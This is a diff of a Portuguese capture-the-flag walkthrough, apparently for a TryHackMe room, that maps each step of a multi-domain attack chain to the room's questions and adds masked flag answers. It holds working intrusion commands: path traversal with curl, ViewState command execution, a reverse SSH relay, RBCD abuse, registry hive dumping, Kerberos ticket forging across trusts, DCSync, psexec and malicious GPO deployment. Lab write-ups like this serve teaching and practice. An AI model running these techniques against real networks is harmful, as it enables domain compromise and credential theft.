@@ -6,7 +6,7 @@ Na versão da sala concluída neste guia, o texto narrativo mencionava 13 flags,
 
 Ferramentas usadas: `curl`, Python 3 com `requests`, Mono e `ysoserial.net`, OpenSSH, `socat`, Impacket, `hashcat`, `smbclient`, `proxychains4`, `gcore`, SQL Server e Group Policy. Mantenha chaves SSH, tickets Kerberos, hashes e hives fora da árvore do repositório, em arquivos locais `0600`.
 
-## 1. Preparar a rede e localizar `stream-web`
+## Preparação: localizar `stream-web`
 
 Inicie a rede pela interface da sala e baixe o perfil VPN específico quando a implantação terminar. Identifique o CIDR da rede-alvo em `ip route show dev tun0`; não inclua o gateway VPN no escopo da varredura. Enumere as portas web nesse CIDR e confira o cabeçalho ou o conteúdo dos serviços encontrados. Na instância analisada, `stream-web` era o servidor IIS/ASP.NET que servia `Default.aspx`.
 
@@ -17,7 +17,7 @@ export STREAM_WEB='http://IP_STREAM_WEB'
 curl -fsS "$STREAM_WEB/Default.aspx" -o stream-home.html
 ```
 
-## 2. Ler arquivos pelo `Download.aspx`
+## Tarefa 1, pergunta 1 - The Stream's Public Face (stream-web)
 
 O parâmetro `file` do endpoint de download aceita `../`, alcançando arquivos fora do diretório previsto. Use o caminho relativo para ler a primeira prova em `App_Data/flag.txt`:
 
@@ -25,6 +25,8 @@ O parâmetro `file` do endpoint de download aceita `../`, alcançando arquivos f
 curl -fsSG --data-urlencode 'file=../App_Data/flag.txt' \
   "$STREAM_WEB/Download.aspx"
 ```
+
+Resposta: `THM{th3...}`
 
 O mesmo problema permite ler `web.config`. Salve o arquivo localmente com permissões restritas, pois ele contém material de autenticação:
 
@@ -36,7 +38,7 @@ curl -fsSG --data-urlencode 'file=../web.config' \
 
 No XML, procure o endereço interno de `DataBus`, o token de serviço e a seção `machineKey`. Esses valores são necessários nas próximas etapas; não copie seus valores específicos para um guia público.
 
-## 3. Usar a chave estática do ViewState
+## Preparação: usar a chave estática do ViewState
 
 O `machineKey` exposto em `web.config` assina o ViewState do ASP.NET. A página inicial fornece `__VIEWSTATEGENERATOR` e `__EVENTVALIDATION`. A assinatura observada é HMAC-SHA1 sobre os bytes do objeto LosFormatter concatenados com o gerador de quatro bytes em ordem *little-endian*. O ViewState enviado no formulário é o Base64 do objeto seguido do MAC.
 
@@ -52,7 +54,7 @@ python3 scripts/sq10_viewstate_exec.py 'whoami'
 
 O POST pode responder HTTP 500 mesmo quando a execução funcionou; confirme `OUTPUT=200` e o resultado de `whoami` obtido pelo endpoint de download.
 
-## 4. Consultar o barramento interno
+## Tarefa 1, pergunta 2 - The Midnight Sweep (stream-broker)
 
 O `web.config` aponta o `DataBus` para um serviço interno que a Kali não alcança diretamente. A partir da execução obtida no `stream-web`, consulte `GET /api/queues` para enumerar as filas e `GET /api/peek?queue=gw.provision` para ler a mensagem retida de provisionamento. **Essas duas leituras funcionaram sem o token de serviço**; o token do XML não é necessário nesta etapa. A mensagem de `gw.provision` entrega o IP do `creek-gw`, a conta `svc-databus` e sua chave SSH atual. Salve a chave localmente com permissão `0600` e não inclua o valor no guia.
 
@@ -66,7 +68,13 @@ $base = '<DATABUS_ENDPOINT_DO_WEB_CONFIG>'
 
 As filas `gw.provision.bak` e `gw.deploy` trazem chaves diferentes: a primeira foi rotacionada; a segunda pertence a outra conta. Use a chave atual indicada em `gw.provision`. Reconsulte `/api/queues` antes de prosseguir: na rede analisada, `broker.identity` apareceu depois que a rede foi renovada por necessidade de tempo, sem ação específica nesse serviço. Não é preciso renovar a rede para forçar essa fila; use a lista realmente publicada na sua instância. `GET /api/peek?queue=broker.identity` retornou um marcador de autoatestação do `stream-broker`, publicado a partir de `/root/flag.txt`; esse `marker` é a resposta para **The Midnight Sweep**.
 
-## 5. Cruzar a fronteira até `creek-gw`
+```powershell
+(Invoke-WebRequest -UseBasicParsing -Uri "$base/api/peek?queue=broker.identity").Content
+```
+
+Resposta: `THM{m1d...}`
+
+## Tarefa 1, pergunta 3 - Where the stream leaves the town (creek-gw)
 
 O SSH do gateway é acessível do `stream-web`, mas filtrado para a Kali. A partir do controle do servidor web, crie um relay TCP reverso da porta SSH do `creek-gw` para uma porta local da Kali. O [cliente PowerShell](scripts/sq10_reverse_client.ps1) em `stream-web` abre uma conexão para o IP VPN da Kali, outra para `creek-gw:22` e copia os fluxos nas duas direções com `CopyToAsync`. O [servidor Python](scripts/sq10_reverse_server.py) na Kali emparelha essa conexão reversa com uma porta SSH local. O [lançador](scripts/sq10_reverse_launch.py) entrega o cliente pelo ViewState. Configure o IP da interface VPN da Kali e os IPs descobertos nesta instância:
 
@@ -106,7 +114,8 @@ with p.open('r+') as f:
     f.truncate()
 PY
 systemctl list-timers --all | grep databus
-# Após o timer executar: cat /tmp/sq10-gateway-flag.txt
+# Após o timer executar:
+cat /tmp/sq10-gateway-flag.txt
 python3 - <<'PY'
 from pathlib import Path
 p = Path('/opt/databus/bin/spool-maint.sh')
@@ -120,13 +129,15 @@ rm -f /tmp/sq10-gateway-flag.txt /tmp/sq10-spool-maint.original
 
 Confira o destino escrito no script e o usuário efetivo do timer antes de aplicá-lo. Se o arquivo não tiver um único `exit 0`, adapte a inserção ao conteúdo observado; o `assert` evita sobrescrever uma versão inesperada.
 
-## 6. Continuar para a rede interna
+Resposta: `THM{d4t...}`
+
+## Preparação: continuar para a rede interna
 
 O DNS e a enumeração da rede a partir do gateway identificaram `creek-fs`, `DC-CREEK` e `DC-CYPHER`. Anote os IPs obtidos na sua instância. `DC-CREEK` pertence ao domínio filho; `DC-CYPHER`, ao domínio pai; a cadeia prossegue por uma relação de confiança com `RANSOMMIT`.
 
 O arquivo `/etc/sssd/sssd.conf` do gateway revela uma conta de serviço para consultas LDAP. Repita a técnica temporária do timer com uma ação que extraia apenas `ldap_default_authtok`, grave-a em arquivo temporário de propriedade de `svc-databus` e modo `0600`, e restaure o script imediatamente após a execução. Remova esse arquivo do gateway depois de copiá-lo para uma pasta `0700` na Kali. Não inclua a senha em comandos persistidos no histórico, capturas de tela ou repositórios. Uma quebra de linha ao final do arquivo torna o bind LDAP inválido; remova-a antes da autenticação. A enumeração de usuários, grupos, SPNs e ACLs do domínio filho apontou `svc-bkpexec` como conta com SPN e permissão `WRITE_PROP` no objeto de computador `CREEK-FS$`.
 
-## 7. Assumir o servidor de arquivos via RBCD
+## Tarefa 1, pergunta 4 - The Town's Records (creek-fs)
 
 Encaminhe Kerberos, LDAP e SMB do `DC-CREEK` pela sessão SSH do gateway. A porta 445 local é necessária para a operação SAMR do Impacket; neste laboratório, o EPM na porta 135 não estava encaminhado e exigiu o ajuste descrito abaixo. Mantenha os túneis em execução durante toda a etapa.
 
@@ -188,9 +199,17 @@ smbclient --use-kerberos=required -p 1445 -I 127.0.0.1 \
 # Dentro do smbclient: cd Users/Administrator/Desktop; get flag.txt
 ```
 
+Leia o `flag.txt` baixado do perfil de Administrator para obter a resposta desta pergunta:
+
+```bash
+cat ./flag.txt
+```
+
+Resposta: `THM{rbc...}`
+
 Depois de preservar qualquer segredo de máquina necessário à etapa seguinte, remova a delegação com `impacket-rbcd -action flush`. O atributo RBCD estava vazio antes da alteração nesta instância; se houver um valor original na sua, faça backup e restaure-o em vez de usar `flush`. A tentativa de excluir `SQ10RB$` com `svc-bkpexec` foi negada porque o criador não recebeu `DELETE` no objeto. Anote o nome e SID da conta temporária para removê-la quando obtiver privilégio administrativo no domínio filho.
 
-## 8. Usar a identidade do `creek-fs` no controlador filho
+## Tarefa 1, pergunta 5 - The Town's Keeper (DC-CREEK)
 
 A conta de computador `CREEK-FS$` pertence ao grupo `Backup Operators` no domínio filho. Com o ticket CIFS de Administrator no servidor de arquivos, é possível salvar cópias temporárias dos hives `SYSTEM` e `SECURITY` pelo serviço Remote Registry. O `secretsdump` remoto travou na leitura de LSA nesta execução; salvar os hives e analisá-los **offline** funcionou. O Impacket espera SMB na porta 445 local, então encaminhe a porta do túnel SMB do FS para outro endereço de loopback:
 
@@ -220,7 +239,13 @@ smbclient --pw-nt-hash -A <AUTH_FILE_0600> -p <PORTA_SMB_DC_CREEK> \
 
 O modo `backup on` é necessário para ler o arquivo com o privilégio de backup da conta. A prova do controlador filho foi obtida diretamente de `Users/Administrator/Desktop/flag.txt`.
 
-## 9. Recuperar a chave do domínio filho
+```bash
+cat ./flag-dc-creek.txt
+```
+
+Resposta: `THM{ch1...}`
+
+## Preparação: recuperar a chave do domínio filho
 
 O mesmo privilégio de backup de `CREEK-FS$` permite salvar `SYSTEM` e `SECURITY` do `DC-CREEK`. Repita `impacket-reg save` usando o NT hash da conta do servidor de arquivos e `-target-ip` apontando ao loopback que encaminha para o controlador. Baixe os dois arquivos de `C:\Windows\Temp` pelo compartilhamento `C$` com `backup on` e analise-os offline:
 
@@ -261,7 +286,7 @@ Este comando devolveu o hash de `krbtgt` do domínio filho. Gere os argumentos s
 
 Com o hash de `krbtgt`, um ticket temporário de Administrator do domínio filho também permite concluir a limpeza da conta `SQ10RB$`, que `svc-bkpexec` não podia excluir. A operação foi feita por SAMR através do SOCKS e confirmou `Successfully deleted SQ10RB$`; o atributo RBCD já havia sido restaurado ao valor vazio. Não mantenha tickets forjados além do laboratório.
 
-## 10. Cruzar a confiança entre filho e pai
+## Tarefa 1, pergunta 6 - The Town's Crown (DC-CYPHER)
 
 O domínio filho `creek.cypher.local` confia em `cypher.local` dentro da mesma floresta. Descubra os SIDs dos dois domínios na sua instância; o RID `519` no domínio pai identifica `Enterprise Admins`. Com o hash de `krbtgt` do filho, o [script de ticket](scripts/sq10_forge_ticket.py) cria um TGT temporário de Administrator do filho com o SID adicional do grupo do pai. O script lê o hash de um arquivo `0600` e não o imprime.
 
@@ -283,6 +308,18 @@ proxychains4 -q -f <PROXYCHAINS_CONFIG> python3 scripts/sq10_dns_wrapper.py \
 ```
 
 O ticket resultante `Administrator@cifs_DC-CYPHER.cypher.local@CYPHER.LOCAL.ccache` permitiu autenticação no compartilhamento administrativo e execução remota como SYSTEM. Use-o para ler `C:\Users\Administrator\Desktop\flag.txt` no `DC-CYPHER`; não inclua a resposta integral no guia público. O `psexec` do Impacket pode emitir `STATUS_PIPE_BROKEN` na saída depois que a leitura foi concluída, mesmo quando removeu o serviço e o executável temporários.
+
+```bash
+export KRB5CCNAME="$PWD/Administrator@cifs_DC-CYPHER.cypher.local@CYPHER.LOCAL.ccache"
+proxychains4 -q -f <PROXYCHAINS_GATEWAY_1082> \
+  python3 scripts/sq10_dns_wrapper.py \
+  /usr/share/doc/python3-impacket/examples/psexec.py -k -no-pass \
+  -target-ip <IP_DC_CYPHER> \
+  'cypher.local/Administrator@DC-CYPHER.cypher.local'
+# No shell remoto: type C:\Users\Administrator\Desktop\flag.txt
+```
+
+Resposta: `THM{3xt...}`
 
 Para solicitar tickets na floresta `RANSOMMIT`, obtenha antes um **TGT nativo do domínio pai**. O TGT do filho com ExtraSID serviu para entrar no pai, mas seu cache CIFS não é um TGT reutilizável para os serviços da outra floresta. Com o ticket CIFS administrativo do pai, faça um DCSync pontual de `CYPHER\krbtgt` e guarde a saída em arquivo privado:
 
@@ -309,7 +346,7 @@ chmod 600 Administrator.ccache
 export KRB5CCNAME="$PWD/Administrator.ccache"
 ```
 
-## 11. Chegar à floresta SUMMIT
+## Preparação: chegar à floresta SUMMIT
 
 O `DC-CYPHER` possui uma confiança florestal bidirecional com `ransommit.summit`. O controlador final `SUMMIT-DC` era alcançável **a partir do DC-CYPHER**, mas não da Kali nem do `creek-gw`. A confiança permitiu consultar LDAP e `SYSVOL` do SUMMIT usando a identidade do controlador pai, porém não deu acesso a `C$`. Os grupos administrativos do SUMMIT não continham membros da floresta CYPHER; portanto, era necessário encontrar uma permissão ou credencial própria da floresta final.
 
@@ -396,7 +433,7 @@ Se a primeira faixa não recuperar a senha, amplie `range(2019, 2031)` para `ran
 
 Valide a senha recuperada com um bind LDAP e uma autenticação SMB no SUMMIT antes de seguir. Guarde o TGS, a lista e a senha somente em arquivos privados temporários; o guia não publica nenhum desses valores.
 
-## 12. Obter a identidade do controlador SUMMIT pela CA
+## Tarefa 1, pergunta 7 - Andy I. Tibet's Office (SUMMIT-DC)
 
 O controlador `SUMMIT-DC` hospeda a CA `Ransommit-Summit-RootCA`. A enumeração da CA e do template `Machine` apontou para a cadeia [Certighost (CVE-2026-54121)](https://github.com/aniqfakhrul/CVE-2026-54121): um computador que controlamos envia um pedido de certificado com um endereço de retorno escolhido e faz a CA consultar os serviços SMB e LDAP desse endereço. A prova de conceito devolve a identidade do controlador, obtém um certificado `.pfx` e usa PKINIT para criar o cache Kerberos `.ccache`. Confira a configuração da CA e o template na sua instância antes de reproduzir o procedimento.
 
@@ -494,7 +531,13 @@ proxychains4 -q -f <PROXYCHAINS_SUMMIT_1083> \
 
 Confirme a leitura via SMB sem publicar o NT hash ou a resposta. Ao encerrar a sala, remova a conta de computador temporária, as tarefas, o bundle, o JSON privado e os artefatos de certificado do controlador pai e da Kali. Preserve os logs necessários ao seu registro privado até verificar as respostas; não deixe o controlador pai com 389/445 indisponíveis.
 
-## 13. Consultar a KMS e alcançar a carteira
+```bash
+cat '<ARQUIVO_PRIVADO_FLAG7>'
+```
+
+Resposta: `THM{adc...}`
+
+## Tarefa 1, pergunta 8 - The Vault Door (summit-wallet)
 
 O memorando do `SUMMIT-DC` descreve cinco partes de uma chave Shamir e exige três partes distintas para reconstruí-la. A KMS do SUMMIT e o servidor de assinatura são dois caminhos para avançar nessa coleta. Na instância analisada, a KMS estava na porta 8080 de um host interno, o servidor de assinatura em outro host e a carteira na porta 8080 de um terceiro host. Descubra seus IPs na sua própria instância. O SOCKS da seção anterior chega ao `SUMMIT-DC`; nesta análise, foi necessária uma segunda ponte através dele para chegar aos hosts de serviço. Não substitua os endereços abaixo pelos IPs de outra instância.
 
@@ -683,7 +726,7 @@ rmdir -- '<DIRETORIO_REMOTO_SHARD2>'
 
 ### Terceiro fragmento: ShardDB e KeyEscrow
 
-A conta `svc_sqlsummit`, recuperada na seção 11, autentica no TDS do `SUMMIT-SQL` como `sysadmin`. Em `ShardDB.dbo.KeyShards`, `ShardId=3` contém um `Payload` criptografado pela chave simétrica `SummitShardKey`. O histórico de backup em `msdb` menciona `KeyEscrow`, mas o arquivo não está no caminho histórico `C:\Windows\Temp\keyescrow.bak`. A pista `C:\ProgramData\Summit\CUSTODY.txt` aponta para Blizzard Bear. Seu perfil local protegido guarda o backup ainda utilizável.
+A conta `svc_sqlsummit`, recuperada na preparação para chegar à floresta SUMMIT, autentica no TDS do `SUMMIT-SQL` como `sysadmin`. Em `ShardDB.dbo.KeyShards`, `ShardId=3` contém um `Payload` criptografado pela chave simétrica `SummitShardKey`. O histórico de backup em `msdb` menciona `KeyEscrow`, mas o arquivo não está no caminho histórico `C:\Windows\Temp\keyescrow.bak`. A pista `C:\ProgramData\Summit\CUSTODY.txt` aponta para Blizzard Bear. Seu perfil local protegido guarda o backup ainda utilizável.
 
 Para ler **somente esse backup** sem substituir bancos existentes, a cadeia validada usou uma GPO descartável aplicada apenas a `SUMMIT-SQL$`. O [script de inventário](scripts/SQ10-Escrow-OneTime.ps1) procura arquivos `.bak` no perfil de `blizzard.bear`, copia o arquivo único para `C:\Windows\Temp\sq10_keyescrow_copy.bak` e concede leitura temporária ao serviço SQL. O [gerador da GPO](scripts/SQ10-Escrow-GPO-Deploy.ps1) cria uma tarefa de computador `TaskV2` com `RegistrationTrigger`, guarda o `gPLink` original e verifica que apenas o computador SQL tem `GpoApply`. O script local executou como `NT AUTHORITY\SYSTEM`. Evite reutilizar nomes/UIDs de tarefas antigas: o disparo ocorre no registro da tarefa.
 
@@ -701,7 +744,7 @@ proxychains4 -q -f "$SQ10_SERVICES_PROXY" \
   --script-file scripts/SQ10-Escrow-OneTime.ps1
 ```
 
-Copie os scripts de criação, limpeza e remoção da GPO para `SUMMIT-DC` pelo **primeiro** SOCKS e execute o primeiro no shell administrativo já aberto na seção 13. O estado de rollback fica no controlador, em `C:\Windows\Temp\SQ10-Escrow-GPO-State.json`:
+Copie os scripts de criação, limpeza e remoção da GPO para `SUMMIT-DC` pelo **primeiro** SOCKS e execute o primeiro no shell administrativo aberto durante esta pergunta. O estado de rollback fica no controlador, em `C:\Windows\Temp\SQ10-Escrow-GPO-State.json`:
 
 ```bash
 for script in SQ10-Escrow-GPO-Deploy.ps1 SQ10-Escrow-GPO-Cleanup.ps1 SQ10-Escrow-GPO-Rollback.ps1; do
@@ -792,6 +835,8 @@ print(data['flag'])
 PY
 ```
 
+Resposta: `THM{the...}`
+
 ## Limpeza do laboratório
 
 Após validar a carteira, remova o banco e a tabela temporários pelo helper SQL. A conta `svc_sqlsummit` **não consegue apagar** a cópia do backup nem o script/status criados por SYSTEM. Para esses três arquivos, o [script de limpeza da GPO](scripts/SQ10-Escrow-GPO-Cleanup.ps1) substitui a tarefa por outra `TaskV2` com novo nome/UID, `RegistrationTrigger` e execução como SYSTEM. Atualize a política no SQL, depois use `verify-clean`: ele falha se ainda existir qualquer um dos três arquivos, o banco ou a tabela.
@@ -825,7 +870,7 @@ Remove-Item -LiteralPath @(
 ) -Force
 ```
 
-Ao encerrar a sala, pare o cliente Python do SOCKS 1084 na Kali. Em um shell administrativo no `SUMMIT-DC`, confirme pelo PID anotado que a linha de comando ainda corresponde à ponte e só então encerre esse processo. Remova o script temporário do controlador e, por último, a ponte anterior do `DC-CYPHER` descrita na seção 11.
+Ao encerrar a sala, pare o cliente Python do SOCKS 1084 na Kali. Em um shell administrativo no `SUMMIT-DC`, confirme pelo PID anotado que a linha de comando ainda corresponde à ponte e só então encerre esse processo. Remova o script temporário do controlador e, por último, a ponte anterior do `DC-CYPHER` descrita na preparação para chegar à floresta SUMMIT.
 
 ```powershell
 $bridgePid = <PID_ANOTADO>
@@ -836,19 +881,6 @@ if ($process -and $process.Name -ieq 'powershell.exe' -and
 }
 Remove-Item -LiteralPath 'C:\Windows\Temp\SQ10-Summit-Bridge.ps1' -Force
 ```
-
-## Perguntas e respostas mascaradas
-
-| Tarefa | # | Pergunta | Resposta mascarada |
-| --- | --- | --- | --- |
-| 1 | 1 | The Stream's Public Face (stream-web) | `THM{th3...}` |
-| 1 | 2 | The Midnight Sweep (stream-broker) | `THM{m1d...}` |
-| 1 | 3 | Where the stream leaves the town (creek-gw) | `THM{d4t...}` |
-| 1 | 4 | The Town's Records (creek-fs) | `THM{rbc...}` |
-| 1 | 5 | The Town's Keeper (DC-CREEK) | `THM{ch1...}` |
-| 1 | 6 | The Town's Crown (DC-CYPHER) | `THM{3xt...}` |
-| 1 | 7 | Andy I. Tibet's Office (SUMMIT-DC) | `THM{adc...}` |
-| 1 | 8 | The Vault Door (summit-wallet) | `THM{the...}` |
 
 ## Arquivos auxiliares
 
